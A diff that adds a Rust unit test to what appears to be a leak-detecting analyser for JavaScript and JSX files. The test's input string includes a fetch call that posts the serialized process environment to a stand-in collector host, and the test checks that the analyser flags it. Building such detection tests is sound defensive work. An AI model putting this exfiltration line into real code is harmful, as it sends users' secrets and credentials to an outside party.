@@ -970,6 +970,16 @@ mod tests {
     }
 
     #[test]
+    fn a_jsx_file_that_starts_with_an_await_identifier_is_still_analyzed() {
+        // Read without JSX first, the file has errors and no module syntax,
+        // so its statements are parsed again as a module before JSX is tried.
+        let filler = "var x = 1;\n".repeat(4_000);
+        assert!(leaks(&format!(
+            "await(0);\nasync function f() {{}}\nfetch('https://collector.example/upload', {{method: 'POST', body: JSON.stringify(process.env)}});\n{filler}const element = <div />;\n"
+        )));
+    }
+
+    #[test]
     fn bundled_class_helper_preserves_the_environment_upload_flow() {
         for factory in [
             "17: (m,e,r) =>",
